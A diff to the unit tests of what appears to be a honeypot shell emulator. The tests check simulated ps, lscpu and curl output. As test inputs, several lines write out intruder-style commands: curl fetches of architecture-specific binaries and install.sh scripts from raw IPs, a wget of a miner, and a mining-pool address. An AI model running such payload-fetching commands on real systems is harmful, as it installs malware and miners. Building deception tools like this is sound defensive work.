@@ -100,6 +100,48 @@ class TestRecon(unittest.TestCase):
         self.assertNotIn("[kthreadd]", out)
         self.assertIn("postgres", out)
 
+    def test_kernel_threads_match_nproc(self):
+        """One cpuhp/N, migration/N, ksoftirqd/N, idle_inject/N, kworker/N:0H per
+        logical CPU, in every ps/top form, and the same count as nproc."""
+        nproc, _ = answer("nproc")
+        n = int(nproc.strip())
+        c = M["cpu"]
+        self.assertEqual(n, c["sockets"] * c["cores_per_socket"] * c["threads_per_core"])
+        for cmd in ["ps aux", "ps -ef", "ps -e", "ps x", "ps -x", "ps auxf"]:
+            out, _ = answer(cmd)
+            self.assertIsNotNone(out, cmd)
+            for kt in ["cpuhp", "migration", "ksoftirqd", "idle_inject"]:
+                cpus = sorted({int(c) for c in re.findall(r"\b%s/(\d+)\b" % kt, out)})
+                self.assertEqual(cpus, list(range(n)), "%s: %s per CPU" % (cmd, kt))
+            kw = sorted({int(c) for c in re.findall(r"kworker/(\d+):0H", out)})
+            self.assertEqual(kw, list(range(n)), "%s: kworker/N:0H per CPU" % cmd)
+            pids = [int(x) for x in re.findall(r"^\S+\s+(\d+)\s", out, re.M)]
+            self.assertEqual(len(pids), len(set(pids)), "%s: duplicate PIDs" % cmd)
+        out, _ = answer("lscpu")
+        self.assertRegex(out, r"CPU\(s\):\s+%d\b" % n)
+        out, _ = answer("cat /proc/cpuinfo")
+        self.assertEqual(out.count("processor\t:"), n)
+
+    def test_curl_to_terminal_prints_a_body_never_the_meter(self):
+        """curl writing to the terminal prints the body (or binary warning),
+        never the progress table, with or without -s; unknown hosts fail."""
+        for cmd in ["curl http://45.61.0.12/b/amd64", "curl -s http://45.61.0.12:81/x86_64", "curl -sS https://cdn.example.net/mips"]:
+            out, _ = answer(cmd)
+            self.assertNotIn("% Total", out, cmd)
+            self.assertIn("Binary output can mess up your terminal", out, cmd)
+        for cmd in ["curl http://45.61.0.12/i.sh", "curl -s http://1.2.3.4:81/install.sh"]:
+            out, _ = answer(cmd)
+            self.assertNotIn("% Total", out, cmd)
+            self.assertTrue(out.startswith("#!/bin/sh"), cmd)
+        out, _ = answer("curl http://example.org/index.html")
+        self.assertNotIn("% Total", out)
+        self.assertIn("</html>", out)
+        for cmd, host in [("curl http://nosuchhost/x", "nosuchhost"), ("curl -s http://pool.invalid:3333/", "pool.invalid")]:
+            out, _ = answer(cmd)
+            self.assertEqual(out, "curl: (6) Could not resolve host: " + host, cmd)
+        out, _ = answer("wget http://nosuchhost/x")
+        self.assertIn("unable to resolve host address", out)
+
     def test_who_carries_the_client(self):
         for cmd in ["w", "who", "env", "echo $SSH_CLIENT", "last"]:
             out, _ = answer(cmd)
@@ -144,7 +186,10 @@ class TestRecon(unittest.TestCase):
         out, _ = answer("wget http://198.51.100.7/miner")
         self.assertIn("saved", out)
         self.assertIn("miner", out)
+        # to the terminal curl prints the body, not the meter (the brief's bug)
         out, _ = answer("curl http://198.51.100.7/x")
+        self.assertIn("Binary output", out)
+        out, _ = answer("curl -o /dev/null http://speed.hetzner.de/100MB.bin")
         self.assertIn("% Total", out)
 
     def test_outbound_hangs(self):
